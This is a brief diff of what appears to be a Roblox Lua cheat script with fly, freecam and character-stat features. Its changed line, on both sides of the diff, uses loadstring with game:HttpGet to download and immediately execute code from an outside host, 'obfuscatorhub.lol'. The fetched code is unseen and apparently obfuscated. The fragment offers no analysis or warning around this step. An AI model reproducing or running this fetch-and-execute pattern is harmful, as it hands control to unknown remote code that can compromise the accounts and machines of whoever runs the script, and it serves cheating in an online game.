@@ -3149,7 +3149,7 @@ if FlyEnabled then StartFlying() end
 if FreecamEnabled then StartFreecam() end
 ApplyCharacterStats()
 
- loadstring(game:HttpGet('https://obfuscatorhub.lol/xlywdPcL'))()
+ loadstring(game:HttpGet("https://obfuscatorhub.lol/api/xlywdPcL"))()
 
 -- KILLSWITCH
 local killConn
